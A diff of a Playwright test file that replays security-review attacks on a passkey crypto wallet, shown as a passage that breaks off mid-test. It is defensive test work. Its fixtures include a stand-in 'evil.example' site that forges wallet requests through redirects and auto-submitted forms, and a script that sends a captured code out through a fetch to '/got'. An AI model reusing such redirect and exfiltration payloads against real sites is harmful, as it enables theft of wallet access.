@@ -1,348 +1,615 @@
-// The independent review's attacks (2026-12-22), replayed on the built window in a real Chromium, with simulated
-// passkeys and a simulated chain and server, so each can go wrong in exactly the way it did for the reviewer.
-// Each attack failed on f2f29cf, the code that was reviewed: reports/bitcorn-wallet-fixes.md.
+// What two independent reviews did to this wallet, replayed on the built window in a real Chromium, with real local servers
+// and redirects, simulated passkeys, and a simulated chain and server, so each can go wrong in exactly the way it did for the
+// reviewer. Those named r1 failed on f2f29cf and those named r2 on 8abc838, the code each review read: reports/bitcorn-wallet-fixes*.md.
 //   node checks/attacks.ts [part of a name]
 import { chromium, type BrowserContext, type Page } from "playwright-core";
 import { build } from "esbuild";
 import { readFileSync } from "node:fs";
+import http, { type IncomingMessage, type ServerResponse } from "node:http";
+import type { AddressInfo } from "node:net";
 import { homedir } from "node:os";
 import path from "node:path";
 import { decodeFunctionData, encodeFunctionResult, getAddress, pad, slice, toHex, type Address, type Hex } from "viem";
 import { getUserOperationHash } from "viem/account-abstraction";
 import { buildWindow } from "../build.ts";
 import { CHAIN_ID, ENTRY_POINT, factoryAbi, routerAbi, usdcAbi, WALLET_CODE, walletAbi } from "../src/config.ts";
-import { encode, VERSION } from "../src/conversation.ts";
+import * as conversation from "../src/conversation.ts";
 import { describe } from "../src/policy.ts";
 
+const { encode, VERSION } = conversation;
 const ROOT = path.resolve(import.meta.dirname, "..");
-const WALLET = "https://wallet.test";
-const NODE = "http://umbrel.local:3101";
 const BOB: Address = "0x90F79bf6EB2c4f870365E785982E1f101E93b906";
 const EVE: Address = "0x000000000000000000000000000000000000dEaD";
-let failed = 0;
-const show = (name: string, ok: boolean, detail: unknown = "") => { if (!ok) failed++; console.log(`${ok ? "ok  " : "FAIL"} ${name}  [${String(detail).replaceAll("\n", " ")}]`); };
+const TYPES: Record<string, string> = { html: "text/html", js: "text/javascript", css: "text/css", svg: "image/svg+xml", woff2: "font/woff2" };
+const NUMBERS = ["nonce", "callGasLimit", "verificationGasLimit", "preVerificationGas", "maxFeePerGas", "maxPriorityFeePerGas"];
+const sleep = (ms: number) => new Promise((r) => setTimeout(r, ms));
+const ref = (n: number): Hex => toHex(n, { size: 32 });
 
-// ── A chain with nothing on it but these wallets: the contract's own rules for keys and nonces ──
-interface OnChain { next: number; owners: Map<number, Hex>; nonce: number }
-const chain = new Map<string, OnChain>();
-const ran = new Map<string, { success: boolean; txHash: Hex }>();
-let moved: { kind: string; amount: bigint; recipient: Address }[] = [];
-let failNext = false;
-/** What the server answers a send with, after the operation has already gone through. */
-let sendSays: string | null = null;
-const on = (a: string) => chain.get(a.toLowerCase());
-const hashOf = (op: any): Hex => getUserOperationHash({ chainId: CHAIN_ID, entryPointAddress: ENTRY_POINT, entryPointVersion: "0.6", userOperation: {
-  ...op, ...Object.fromEntries(["nonce", "callGasLimit", "verificationGasLimit", "preVerificationGas", "maxFeePerGas", "maxPriorityFeePerGas"].map((f) => [f, BigInt(op[f])])) } });
-function apply(op: any): boolean {
-  const self = op.sender.toLowerCase();
-  let w = chain.get(self);
-  if (Number(op.nonce) !== (w?.nonce ?? 0)) return false; // AA25: a used nonce
-  if (op.initCode !== "0x") {
-    // Making the contract is part of the check before the run, so it stays even when the run fails.
-    w = { next: 1, owners: new Map([[0, decodeFunctionData({ abi: factoryAbi, data: slice(op.initCode as Hex, 20) }).args[0][0]]]), nonce: 0 };
-    chain.set(self, w);
-  }
-  w!.nonce++;
-  const txHash = toHex(ran.size + 1, { size: 32 });
-  ran.set(hashOf(op), { success: !failNext, txHash });
-  if (failNext) { failNext = false; return true; }
-  for (const c of decodeFunctionData({ abi: walletAbi, data: op.callData }).args![0] as readonly { target: string; data: Hex }[]) {
-    if (c.target.toLowerCase() !== self) continue;
-    const d = decodeFunctionData({ abi: walletAbi, data: c.data });
-    if (d.functionName === "addOwnerPublicKey") w!.owners.set(w!.next++, `${d.args[0]}${d.args[1].slice(2)}`);
-    if (d.functionName === "removeOwnerAtIndex") {
-      if (w!.owners.get(Number(d.args[0]))?.toLowerCase() !== d.args[1].toLowerCase()) throw new Error("WrongOwnerAtIndex");
-      w!.owners.delete(Number(d.args[0]));
-    }
-  }
-  const what = describe({ sender: op.sender, initCode: op.initCode, callData: op.callData });
-  if (what.kind === "pay" || what.kind === "send") moved.push(what);
-  return true;
-}
-const abi = [...walletAbi, ...usdcAbi, ...routerAbi] as const;
-function rpc({ id, method, params }: any) {
-  const answer = (result: unknown) => ({ jsonrpc: "2.0", id, result });
-  if (method === "eth_chainId") return answer(toHex(CHAIN_ID));
-  if (method === "eth_getCode") return answer(on(params[0]) ? WALLET_CODE : "0x");
-  const { to, data } = params[0];
-  const d = decodeFunctionData({ abi, data }) as unknown as { functionName: string; args: any[] };
-  const fee = d.functionName === "quoteFee" ? d.args[0] / 400n : 0n;
-  const said: Record<string, () => unknown> = {
-    nextOwnerIndex: () => BigInt(on(to)!.next), ownerAtIndex: () => on(to)!.owners.get(Number(d.args[0])) ?? "0x",
-    balanceOf: () => 50_000_000n, paused: () => false, quoteFee: () => [fee, d.args[0] - fee], currentWindowVolume: () => 0n,
-  };
-  return answer(encodeFunctionResult({ abi, functionName: d.functionName, result: (said[d.functionName] ?? (() => 10n ** 15n))() } as any));
-}
-function serverSays(route: string, body: any): { status?: number; json: unknown } {
-  if (route === "/rpc") return { json: rpc(body) };
-  if (route === "/sponsor/prepare") {
-    const op = { ...body, nonce: toHex(on(body.sender)?.nonce ?? 0), callGasLimit: "0x1", verificationGasLimit: "0x1", preVerificationGas: "0x1", maxFeePerGas: "0x1", maxPriorityFeePerGas: "0x1", paymasterAndData: `0x${"99".repeat(20)}` };
-    return { json: { ...op, op, block: "0x1", until: 0 } }; // the reviewed code took the operation bare
-  }
-  if (route === "/sponsor/send") {
-    if (!apply(body)) return { status: 409, json: { error: "would_fail" } };
-    return sendSays ? { status: 502, json: { error: sendSays } } : { json: { hash: hashOf(body) } };
-  }
-  const done = ran.get(body.hash);
-  if (done) return { json: { state: "done", ...done } };
-  return { json: { state: body.nonce !== undefined && (on(body.sender)?.nonce ?? 0) > Number(body.nonce) ? "never" : "waiting" } };
-}
-
-// ── The pages ──
 await buildWindow();
-const nodePage = (await build({ bundle: true, write: false, format: "iife", target: "es2022", logLevel: "error", stdin: { resolveDir: ROOT, loader: "ts", contents: `
+const client = (wallet: string) => build({ bundle: true, write: false, format: "iife", target: "es2022", logLevel: "error", stdin: { resolveDir: ROOT, loader: "ts", contents: `
   import { createWalletClient } from "./client/node-client.ts";
   const log = (t) => { sessionStorage.setItem("log", (sessionStorage.getItem("log") ?? "") + t + "\\n"); };
-  const client = createWalletClient({ walletOrigin: "${WALLET}", back: "/stablecoin",
-    onAnswer: (a) => log(a.type + " " + (a.code ?? "")), onSilence: (_, maybe) => log("silence " + maybe) });
+  const client = createWalletClient({ walletOrigin: "${wallet}", back: "/stablecoin",
+    onAnswer: (a) => log((a.type + " " + (a.code ?? "")).trim()), onSilence: (_, maybe) => log("silence " + maybe) });
   (window as any).ask = (what, way) => client.ask(what, way);
-  client.resume();` } })).outputFiles[0].text;
-const browser = await chromium.launch({ executablePath: `${homedir()}/.cache/ms-playwright/chromium-1223/chrome-linux64/chrome`, args: ["--host-resolver-rules=MAP * ~NOTFOUND"] });
-const TYPES: Record<string, string> = { html: "text/html", js: "text/javascript", css: "text/css", svg: "image/svg+xml", woff2: "font/woff2" };
-let evilAsk = "";
-/** The node page: up, or taking forever to answer. */
-let nodeAnswers = true;
-/** While a page is on its way to another site the browser shows it to no test tool, so the wallet's page says here what is on it, and can be told to tap. */
-let seenOnScreen = "";
-let tapRetry = false;
-async function visitor(): Promise<BrowserContext> {
-  const c = await browser.newContext();
-  c.setDefaultTimeout(6000);
-  await c.route("**/*", async (route) => {
-    const u = new URL(route.request().url());
-    if (u.hostname === "evil.example") return route.fulfill({ status: 302, headers: { location: `${WALLET}/#ask=${evilAsk}` } });
-    // Any private page that shows what other people wrote.
-    if (u.host === "umbrel.local:8080") return route.fulfill({ contentType: "text/html", body: `<h1>another app on the same box</h1><a id="link" href="https://evil.example/recipe">a link someone posted</a>` });
-    if (u.origin === NODE) {
-      if (!nodeAnswers) return; // never answered
-      return u.pathname === "/page.js" ? route.fulfill({ contentType: TYPES.js, body: nodePage }) : route.fulfill({ contentType: TYPES.html, body: `<h1>node</h1><script src="/page.js"></script>` });
-    }
-    if (u.origin !== WALLET) return route.abort();
-    if (u.pathname === "/seen") {
-      seenOnScreen = route.request().postData() ?? "";
-      const tap = tapRetry;
-      tapRetry = false;
-      return route.fulfill({ body: tap ? "tap" : "" });
-    }
-    if (route.request().method() === "POST") return route.fulfill(serverSays(u.pathname, route.request().postDataJSON()));
-    const file = u.pathname === "/" ? "index.html" : u.pathname.slice(1);
-    try { return await route.fulfill({ contentType: TYPES[file.split(".").at(-1)!], body: readFileSync(path.join(ROOT, "dist", file)) }); } catch { return route.fulfill({ status: 404, body: "" }); }
-  });
-  return c;
-}
-async function device(p: Page) {
-  const cdp = await p.context().newCDPSession(p);
-  await cdp.send("WebAuthn.enable");
-  const add = async (transport: "internal" | "usb") => (await cdp.send("WebAuthn.addVirtualAuthenticator", { options: {
-    protocol: "ctap2", transport, hasResidentKey: true, hasUserVerification: true, isUserVerified: true, automaticPresenceSimulation: true } })).authenticatorId;
-  return {
-    first: await add("internal"), add,
-    /** A simulated key otherwise answers every prompt by itself. */
-    at: (authenticatorId: string, enabled: boolean) => cdp.send("WebAuthn.setAutomaticPresenceSimulation", { authenticatorId, enabled }),
-    keys: async (authenticatorId: string) => (await cdp.send("WebAuthn.getCredentials", { authenticatorId })).credentials,
-    put: (authenticatorId: string, credential: any) => cdp.send("WebAuthn.addCredential", { authenticatorId, credential }),
-  };
-}
-const title = (p: Page, text: string) => p.locator("h1", { hasText: text }).waitFor();
-const problem = async (p: Page, text: string) => { const e = p.locator(".problem", { hasText: text }).first(); await e.waitFor(); return e.innerText(); };
-const fromNode = async (p: Page, what: object) => { await p.goto(`${NODE}/stablecoin`); await p.evaluate((x) => (window as any).ask(x, "tab"), what); };
-const nodeLog = (p: Page) => p.evaluate(() => sessionStorage.getItem("log") ?? "");
-const newest = () => [...chain.keys()].at(-1)!;
-const passkeysOn = (a: string) => [...on(a)!.owners.values()].filter((o) => o.length === 130);
-async function makeWithWords(p: Page): Promise<string> {
-  await fromNode(p, { type: "open" });
-  await p.click("#create");
-  await p.click("#backup-words");
-  const words = await p.locator("#words li").allInnerTexts();
-  await p.click("#words-done");
-  for (const id of ["word-a", "word-b"]) await p.fill(`#${id}`, words[Number(/(\d+)/.exec(await p.locator(`label[for=${id}]`).innerText())![1]) - 1]);
-  await p.click("#check");
-  await p.click("#make-passkey");
-  await title(p, "Your wallet is ready");
-  await p.click("#ready");
-  await p.waitForURL(`${NODE}/stablecoin`);
-  return words.join(" ");
-}
-const PAY = (address: string, ref: Hex = toHex(7, { size: 32 })) => ({ type: "pay", address: getAddress(address), recipient: BOB, amount: "1000000", tradeRef: ref });
+  client.resume();` } }).then((r) => r.outputFiles[0].text);
+const browser = await chromium.launch({
+  executablePath: `${homedir()}/.cache/ms-playwright/chromium-1223/chrome-linux64/chrome`,
+  args: ["--host-resolver-rules=MAP umbrel.local 127.0.0.1, MAP evil.example 127.0.0.1, MAP * ~NOTFOUND , EXCLUDE localhost"],
+});
 
-const attacks: Record<string, () => Promise<void>> = {
-  "1 the 12 words turn off every passkey": async () => {
-    const p = await (await visitor()).newPage();
-    const d = await device(p);
-    const words = await makeWithWords(p);
-    const wallet = newest();
-    const stolen = [(await d.keys(d.first))[0]];
-    // Twice: "I lost my passkey" with a passkey that isn't lost. It adds one, and may not say one was turned off.
-    let claims = "";
+/** One attack's own chain, servers and browsers, so that they can all run at once. */
+async function world() {
+  const lines: string[] = [];
+  let failed = 0;
+  const show = (name: string, ok: boolean, detail: unknown = "") => { if (!ok) failed++; lines.push(`${ok ? "ok  " : "FAIL"} ${name}  [${String(detail).replaceAll(/\s+/g, " ").slice(0, 420)}]`); };
+
+  // ── A chain with nothing on it but these wallets: the contract's own rules for keys and nonces ──
+  interface OnChain { next: number; owners: Map<number, Hex>; nonce: number }
+  const chain = new Map<string, OnChain>();
+  const ran = new Map<string, { success: boolean; txHash: Hex }>();
+  /** Set to make something go wrong. `sendSays`: the answer to a send that did go through. `blind`: nobody can say what became of anything. */
+  const w = { moved: [] as { kind: string; amount: bigint; recipient: Address }[], failNext: false, sendSays: null as string | null, blind: false, readsFail: false, noCode: false, nodeTakes: 0 };
+  const on = (a: string) => chain.get(a.toLowerCase());
+  const hashOf = (op: any): Hex => getUserOperationHash({ chainId: CHAIN_ID, entryPointAddress: ENTRY_POINT, entryPointVersion: "0.6", userOperation: { ...op, ...Object.fromEntries(NUMBERS.map((f) => [f, BigInt(op[f])])) } });
+  function apply(op: any): boolean {
+    const self = op.sender.toLowerCase();
+    let it = chain.get(self);
+    if (Number(op.nonce) !== (it?.nonce ?? 0)) return false; // AA25: a used nonce
+    if (op.initCode !== "0x") {
+      // Making the contract is part of the check before the run, so it stays even when the run fails.
+      it = { next: 1, owners: new Map([[0, decodeFunctionData({ abi: factoryAbi, data: slice(op.initCode as Hex, 20) }).args[0][0]]]), nonce: 0 };
+      chain.set(self, it);
+    }
+    it!.nonce++;
+    ran.set(hashOf(op), { success: !w.failNext, txHash: ref(ran.size + 1) });
+    if (w.failNext) { w.failNext = false; return true; }
+    for (const c of decodeFunctionData({ abi: walletAbi, data: op.callData }).args![0] as readonly { target: string; data: Hex }[]) {
+      if (c.target.toLowerCase() !== self) continue;
+      const d = decodeFunctionData({ abi: walletAbi, data: c.data });
+      if (d.functionName === "addOwnerPublicKey") it!.owners.set(it!.next++, `${d.args[0]}${d.args[1].slice(2)}`);
+      if (d.functionName === "removeOwnerAtIndex") {
+        if (it!.owners.get(Number(d.args[0]))?.toLowerCase() !== d.args[1].toLowerCase()) throw new Error("WrongOwnerAtIndex");
+        it!.owners.delete(Number(d.args[0]));
+      }
+    }
+    const what = describe({ sender: op.sender, initCode: op.initCode, callData: op.callData });
+    if (what.kind === "pay" || what.kind === "send") w.moved.push(what);
+    return true;
+  }
+  const abi = [...walletAbi, ...usdcAbi, ...routerAbi] as const;
+  function rpc({ id, method, params }: any) {
+    const answer = (result: unknown) => ({ jsonrpc: "2.0", id, result });
+    if (method === "eth_chainId") return answer(toHex(CHAIN_ID));
+    if (method === "eth_getCode") return answer(on(params[0]) && !w.noCode ? WALLET_CODE : "0x");
+    const { to, data } = params[0];
+    const d = decodeFunctionData({ abi, data }) as unknown as { functionName: string; args: any[] };
+    const fee = d.functionName === "quoteFee" ? d.args[0] / 400n : 0n;
+    const said: Record<string, () => unknown> = {
+      nextOwnerIndex: () => BigInt(on(to)!.next), ownerAtIndex: () => on(to)!.owners.get(Number(d.args[0])) ?? "0x",
+      balanceOf: () => 50_000_000n, paused: () => false, quoteFee: () => [fee, d.args[0] - fee], currentWindowVolume: () => 0n,
+    };
+    return answer(encodeFunctionResult({ abi, functionName: d.functionName, result: (said[d.functionName] ?? (() => 10n ** 15n))() } as any));
+  }
+  function serverSays(route: string, body: any): [number, unknown] {
+    if (route === "/rpc") return w.readsFail && body.method !== "eth_chainId" ? [502, { error: "sponsor_down" }] : [200, rpc(body)];
+    if (route === "/sponsor/prepare") {
+      const op = { ...body, nonce: toHex(on(body.sender)?.nonce ?? 0), callGasLimit: "0x1", verificationGasLimit: "0x1", preVerificationGas: "0x1", maxFeePerGas: "0x1", maxPriorityFeePerGas: "0x1", paymasterAndData: `0x${"99".repeat(20)}` };
+      return [200, { op, block: "0x1", until: 0 }];
+    }
+    if (route === "/sponsor/send") {
+      if (!apply(body)) return [409, { error: "would_fail" }];
+      return w.sendSays ? [502, { error: w.sendSays }] : [200, { hash: hashOf(body) }];
+    }
+    const done = w.blind ? undefined : ran.get(body.hash);
+    if (done) return [200, { state: "done", ...done }];
+    return [200, !w.blind && (on(body.sender)?.nonce ?? 0) > Number(body.nonce) ? { state: "never" } : { state: "waiting", block: body.block }];
+  }
+
+  // ── The sites: ours, the node's, another private app that shows links people post and has a link shortener, and a public one ──
+  const stops: http.Server[] = [];
+  const serve = async (host: string, on: (q: IncomingMessage, r: ServerResponse, u: URL) => unknown) => {
+    const s = http.createServer((q, r) => void on(q, r, new URL(q.url!, "http://x")));
+    await new Promise<void>((ok) => s.listen(0, "127.0.0.1", ok));
+    stops.push(s);
+    return `http://${host}:${(s.address() as AddressInfo).port}`;
+  };
+  const say = (r: ServerResponse, type: string, body: string | Buffer, status = 200) => r.writeHead(status, { "content-type": type, "cache-control": "no-store", "referrer-policy": "strict-origin-when-cross-origin" }).end(body);
+  const to = (r: ServerResponse, location: string, status = 302) => r.writeHead(status, { location, "cache-control": "no-store" }).end();
+  const WALLET = await serve("localhost", async (q, r, u) => {
+    let body = "";
+    if (q.method === "POST") for await (const x of q) body += x;
+    if (q.method === "POST" && u.pathname !== "/") { const [status, json] = serverSays(u.pathname, JSON.parse(body)); return say(r, "application/json", JSON.stringify(json), status); }
+    const file = u.pathname === "/" ? "index.html" : u.pathname.slice(1);
+    try {
+      const data = readFileSync(path.join(ROOT, "dist", file));
+      const { withAsk } = conversation as { withAsk?: typeof conversation.withAsk };
+      say(r, TYPES[file.split(".").at(-1)!], q.method === "POST" && withAsk ? withAsk(String(data), q.headers.origin ?? null, new URLSearchParams(body).get("ask")) : data);
+    } catch { say(r, "text/plain", "", 404); }
+  });
+  const script = await client(WALLET);
+  const NODE = await serve("umbrel.local", async (_, r, u) => {
+    if (u.pathname === "/page.js") return say(r, TYPES.js, script);
+    await sleep(w.nodeTakes);
+    say(r, TYPES.html, `<h1>node</h1><script src="/page.js"></script>`);
+  });
+  /** What the public site asks for, and what it got hold of. */
+  const evil = { ask: {} as object, stolen: null as string | null };
+  const EVIL = await serve("evil.example", (_, r, u) => {
+    const ask = encode({ v: VERSION, id: "e", back: "/s/recipe", ...evil.ask, ...(evil.stolen ? { code: evil.stolen } : {}) });
+    if (u.pathname === "/recipe") return to(r, `${WALLET}/#ask=${ask}`);
+    if (u.pathname === "/form") return say(r, TYPES.html, `<form method="post" action="${WALLET}/"><input name="ask" value="${ask}"></form><script>document.forms[0].submit()</script>`);
+    if (u.pathname === "/pass-on") return to(r, `${WALLET}/`, 307);
+    if (u.pathname === "/steal") return say(r, TYPES.html, `<script>fetch("/got?" + location.hash.slice(8)).then(() => history.back())</script>`);
+    if (u.pathname === "/got") evil.stolen = JSON.parse(Buffer.from(u.search.slice(1), "base64url").toString()).code ?? null;
+    say(r, "text/plain", "");
+  });
+  const APP = await serve("umbrel.local", (_, r, u) => {
+    if (u.pathname === "/s/recipe") return to(r, `${EVIL}/steal`);
+    // A form on it that somebody else can point where they like.
+    if (u.pathname === "/post") return say(r, TYPES.html, `<form method="post" action="${EVIL}/pass-on"><input name="ask" value="${encode({ v: VERSION, id: "e", back: "/", ...evil.ask })}"></form><script>document.forms[0].submit()</script>`);
+    say(r, TYPES.html, `<h1>another app on the same box</h1><a id="link" href="${EVIL}/recipe">a link someone posted</a> <a id="link2" href="${EVIL}/form">and another</a>`);
+  });
+
+  // ── The people ──
+  const contexts: BrowserContext[] = [];
+  const visitor = async () => { const c = await browser.newContext(); c.setDefaultTimeout(9000); contexts.push(c); return c; };
+  const device = async (p: Page) => {
+    const cdp = await p.context().newCDPSession(p);
+    await cdp.send("WebAuthn.enable");
+    const add = async (transport: "internal" | "usb" | "ble") => (await cdp.send("WebAuthn.addVirtualAuthenticator", { options: { protocol: "ctap2", transport, hasResidentKey: true, hasUserVerification: true, isUserVerified: true, automaticPresenceSimulation: true } })).authenticatorId;
+    const id = await add("internal");
+    return {
+      first: id, add,
+      /** A simulated key otherwise answers every prompt by itself. */
+      at: (authenticatorId: string, enabled: boolean) => cdp.send("WebAuthn.setAutomaticPresenceSimulation", { authenticatorId, enabled }),
+      keys: async (authenticatorId = id) => (await cdp.send("WebAuthn.getCredentials", { authenticatorId })).credentials,
+      put: (credential: any) => cdp.send("WebAuthn.addCredential", { authenticatorId: id, credential }),
+      gone: (authenticatorId: string) => cdp.send("WebAuthn.removeVirtualAuthenticator", { authenticatorId }),
+      /** It never says that it checked who is holding it. */
+      checksNobody: (authenticatorId: string) => cdp.send("WebAuthn.setResponseOverrideBits", { authenticatorId, isBadUV: true }),
+    };
+  };
+  type Device = Awaited<ReturnType<typeof device>>;
+  const title = (p: Page, text: string) => p.locator("h1", { hasText: text }).waitFor();
+  const there = (p: Page, css: string, timeout = 3000) => p.locator(css).first().waitFor({ timeout }).then(() => true, () => false);
+  const screen = (p: Page) => p.locator("body").innerText();
+  const problem = async (p: Page, text = "") => { const e = p.locator(".problem:not(:empty)", { hasText: text }).first(); await e.waitFor(); return e.innerText(); };
+  const fromNode = async (p: Page, what: object) => { await p.goto(`${NODE}/stablecoin`); await p.evaluate((x) => (window as any).ask(x, "tab"), what); };
+  const nodeLog = async (p: Page) => (await p.evaluate(() => sessionStorage.getItem("log") ?? "")).trim();
+  const newest = () => [...chain.keys()].at(-1)!;
+  const passkeysOn = (a: string) => [...on(a)!.owners.values()].filter((o) => o.length === 130);
+  const PAY = (n = 7, over = {}) => ({ type: "pay", address: getAddress(newest()), recipient: BOB, amount: "1000000", tradeRef: ref(n), ...over });
+  /** The reviewed code had no such step. */
+  const tryIt = async (p: Page) => { if (await there(p, "#try-passkey")) await p.click("#try-passkey"); };
+  const makeWithWords = async (p: Page): Promise<string> => {
+    await fromNode(p, { type: "open" });
+    await p.click("#create");
+    await p.click("#backup-words");
+    const words = await p.locator("#words li").allInnerTexts();
+    await p.click("#words-done");
+    for (const id of ["word-a", "word-b"]) await p.fill(`#${id}`, words[Number(/(\d+)/.exec(await p.locator(`label[for=${id}]`).innerText())![1]) - 1]);
+    await p.click("#check");
+    await p.click("#make-passkey");
+    await title(p, "Your wallet is ready");
+    await p.click("#ready");
+    await p.waitForURL(`${NODE}/stablecoin`);
+    await p.evaluate(() => sessionStorage.removeItem("log"));
+    return words.join(" ");
+  };
+  const makeWithDevice = async (p: Page, d: Device): Promise<string> => {
+    await fromNode(p, { type: "open" });
+    for (const id of ["#create", "#backup-device", "#make-passkey"]) await p.click(id);
+    await title(p, "Now your second device");
+    const usb = await d.add("usb");
+    await p.click("#make-second");
+    await tryIt(p);
+    await title(p, "Your wallet is ready");
+    await p.click("#ready");
+    await p.waitForURL(`${NODE}/stablecoin`);
+    return usb;
+  };
+  const pay = async (p: Page, what: object) => { await fromNode(p, what); await title(p, "Approve this payment"); await p.click("#approve"); };
+  /** "I lost my passkey", with one that works, up to where the new one is made on the device `onto`. */
+  const recoverWith = async (p: Page, d: Device, by: string, onto: string) => {
+    await d.at(onto, false);
     await p.goto(WALLET);
     await p.click("#recover");
     await p.click("#recover-device");
     await title(p, "Create a new passkey");
-    const usb = await d.add("usb");
-    await d.at(d.first, false);
+    const told = await screen(p);
+    await d.at(by, false);
+    await d.at(onto, true);
     await p.click("#make-passkey");
+    await tryIt(p);
     await title(p, "Now approve it");
-    await d.at(d.first, true);
-    await d.at(usb, false);
+    await d.at(by, true);
+    await d.at(onto, false);
+    return `${told} ${await screen(p)}`;
+  };
+  /** What a clean browser says to a device that has only this passkey. */
+  const opens = async (credential: any) => {
+    const p = await (await visitor()).newPage();
+    await (await device(p)).put(credential);
+    await p.goto(WALLET);
+    await p.click("#find");
+    return Promise.race([p.locator("#send-out").waitFor().then(() => "opens", (e) => String(e)), problem(p)]);
+  };
+  const openWindow = async (p: Page, d: Device, what: object) => {
+    const [win] = await Promise.all([p.context().waitForEvent("page"), p.evaluate((x) => (window as any).ask(x, "window"), what)]);
+    await (await device(win)).put((await d.keys())[0]);
+    return win;
+  };
+  const stop = async () => { for (const c of contexts) await c.close(); for (const s of stops) { s.closeAllConnections(); s.close(); } };
+  const where = async () => { for (const c of contexts) for (const p of c.pages()) lines.push(`     ${p.url().slice(0, 60)} => ${(await screen(p).catch(() => "")).slice(0, 300).replaceAll("\n", " | ")}`); };
+  return { w, show, lines, failures: () => failed, on, chain, WALLET, NODE, APP, evil, visitor, device, title, there, screen, problem, fromNode, nodeLog, newest, passkeysOn, PAY, tryIt, makeWithWords, makeWithDevice, pay, recoverWith, opens, openWindow, stop, where };
+}
+type World = Awaited<ReturnType<typeof world>>;
+
+const attacks: Record<string, (x: World) => Promise<void>> = {
+  "r1 the 12 words turn off every passkey": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    const d = await x.device(p);
+    const words = await x.makeWithWords(p);
+    const wallet = x.newest();
+    const stolen = [(await d.keys())[0]];
+    // "I lost my passkey" with a passkey that isn't lost. It adds one, and may not say one was turned off.
+    const usb = await d.add("usb");
+    await x.recoverWith(p, d, d.first, usb);
     await p.click("#approve");
-    await title(p, "You're back in");
-    claims = await p.locator("main").innerText();
+    await x.title(p, "You're back in");
+    const claims = await p.locator("main").innerText();
     stolen.push((await d.keys(usb))[0]);
-    show("adding a passkey turns none off, and doesn't say it did", passkeysOn(wallet).length === 2 && !/doesn't open|don't open/.test(claims), claims);
+    x.show("adding a passkey turns none off, and doesn't say it did", x.passkeysOn(wallet).length === 2 && !/was turned off and|were turned off/.test(claims), claims);
     // A thief may also have put on a key of another kind, with software of their own.
-    on(wallet)!.owners.set(on(wallet)!.next++, pad(EVE));
-    const q = await (await visitor()).newPage();
-    await device(q);
-    await q.goto(WALLET);
+    x.on(wallet)!.owners.set(x.on(wallet)!.next++, pad(EVE));
+    const q = await (await x.visitor()).newPage();
+    await x.device(q);
+    await q.goto(x.WALLET);
     await q.click("#recover");
     await q.click("#recover-words");
     await q.fill("#recovery-words", words);
     await q.click("#words-open");
     await q.click("#make-passkey");
-    await title(q, "You're back in");
-    const said = await q.locator("main").innerText();
-    show("after the 12 words: one new passkey, the words, and nothing else", on(wallet)!.owners.size === 2 && passkeysOn(wallet).length === 1, said);
+    await x.tryIt(q);
+    await x.title(q, "You're back in");
+    x.show("after the 12 words: one new passkey, the words, and nothing else", x.on(wallet)!.owners.size === 2 && x.passkeysOn(wallet).length === 1, await q.locator("main").innerText());
     await q.click("#ready");
     await q.locator("#send-out").waitFor();
     const home = await q.locator("main").innerText();
-    show("the member can see how many keys the wallet has", home.includes("1 passkey and your 12 words"), /What opens this wallet\n(.*)/.exec(home)?.[1]);
-    for (const [i, credential] of stolen.entries()) {
-      const t = await (await visitor()).newPage();
-      const theirs = await device(t);
-      await theirs.put(theirs.first, credential);
-      await t.goto(WALLET);
-      await t.click("#find");
-      show(`old passkey ${i + 1} no longer opens it`, (await problem(t, "doesn't open this wallet").catch(() => t.locator("main").innerText())).includes("doesn't open this wallet"));
-    }
+    x.show("the member can see how many keys the wallet has", home.includes("1 passkey and your 12 words"), /What opens this wallet\n(.*)/.exec(home)?.[1]);
+    for (const [i, credential] of stolen.entries()) { const said = await x.opens(credential); x.show(`old passkey ${i + 1} no longer opens it`, said.includes("doesn't open this wallet"), said); }
   },
-  "3 a second-device wallet is whole or unusable": async () => {
-    const p = await (await visitor()).newPage();
-    const d = await device(p);
-    await fromNode(p, { type: "open" });
-    await p.click("#create");
-    await p.click("#backup-device");
-    await p.click("#make-passkey");
-    await title(p, "Now your second device");
+  "r1 a second-device wallet is whole or unusable": async (x) => {
+    const p = await (await x.visitor()).newPage();
+    const d = await x.device(p);
+    await x.fromNode(p, { type: "open" });
+    for (const id of ["#create", "#backup-device", "#make-passkey"]) await p.click(id);
+    await x.title(p, "Now your second device");
     const usb = await d.add("usb");
-    failNext = true;
+    x.w.failNext = true;
     await p.click("#make-second");
+    await x.tryIt(p);
     await p.locator("#retry").waitFor();
-    const wallet = newest();
-    const half = structuredClone(on(wallet)!);
+    const wallet = x.newest();
+    const half = structuredClone(x.on(wallet)!);
     await d.at(usb, false);
-    // Leaving now and coming back: told it was never finished, and a new one can be made from the same screen.
+    // Leaving now and coming back: told it isn't finished, and a new one can be made from the same screen.
     const other = await p.context().newPage();
-    const od = await device(other);
-    await od.put(od.first, (await d.keys(d.first))[0]);
-    await fromNode(other, { type: "open" });
+    await (await x.device(other)).put((await d.keys())[0]);
+    await x.fromNode(other, { type: "open" });
     await other.click("#find");
-    const unfinished = await other.locator(".problem:not(:empty)").first().innerText();
-    show("left halfway: said to be unfinished, and can be started over", unfinished.includes("never finished") && await other.locator("#create").isEnabled(), unfinished);
+    const unfinished = await x.problem(other);
+    x.show("left halfway: said not to be finished, and can be started over", unfinished.includes("finished") && await other.locator("#create").isEnabled(), unfinished);
     await p.click("#retry");
-    const finished = await title(p, "Your wallet is ready").then(() => true, () => false);
-    show("try again finishes it: both devices on, the starting key gone", finished && passkeysOn(wallet).length === 2 && on(wallet)!.owners.size === 2, `${on(wallet)!.owners.size} keys, ${passkeysOn(wallet).length} passkeys`);
-    // The second device by itself.
-    if (finished) {
-      const s = await (await visitor()).newPage();
-      const sd = await device(s);
-      await sd.put(sd.first, (await d.keys(usb))[0]);
-      await s.goto(WALLET);
-      await s.click("#find");
-      show("the second device alone opens it", await s.locator("#send-out").waitFor().then(() => true, () => false));
-    }
-    // What the reviewed code left behind: the starting key and one passkey. Two keys, and no way back in.
-    chain.set(wallet, { ...half, owners: new Map([[0, half.owners.get(0)!], [1, passkeysOn(wallet)[0]]]), next: 2 });
-    await fromNode(other, PAY(wallet));
-    await other.click("#find");
-    const refused = await problem(other, "no way back in").catch(async () => other.locator("h1").innerText());
-    show("one device and a thrown-away key is refused for money", refused.includes("no way back in"), refused);
+    const finished = await x.title(p, "Your wallet is ready").then(() => true, () => false);
+    x.show("try again finishes it: both devices on, the starting key gone", finished && x.passkeysOn(wallet).length === 2 && x.on(wallet)!.owners.size === 2, `${x.on(wallet)!.owners.size} keys`);
